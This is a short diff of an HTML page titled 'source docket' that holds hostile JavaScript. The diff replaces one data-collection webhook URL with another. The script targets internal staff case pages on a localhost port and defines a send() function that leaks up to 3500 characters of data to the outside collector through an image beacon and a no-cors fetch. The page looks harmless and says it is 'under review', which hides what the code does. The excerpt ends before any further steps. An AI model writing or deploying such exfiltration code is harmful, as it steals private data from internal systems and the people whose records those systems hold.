@@ -1,6 +1,6 @@
 <!doctype html><meta charset="utf-8"><title>source docket</title><body>under review</body>
 <script>
-const C="https://webhook.site/3bf4dffb-5f62-460a-9cb4-2a14a067c927";
+const C="https://inspect.hookdeck.com/e/yd3cznnizrub1e";
 const TARGET="https://127.0.0.1:8443/staff/cases/BT-017/graph.mjs";
 const CASE="https://127.0.0.1:8443/staff/cases/BT-017";
 const send=(t,d)=>{const q=`?t=${encodeURIComponent(t)}&d=${encodeURIComponent(String(d).slice(0,3500))}&_=${Math.random()}`;try{new Image().src=C+q;}catch{}try{fetch(C+q,{mode:"no-cors",keepalive:true}).catch(()=>{});}catch{}};
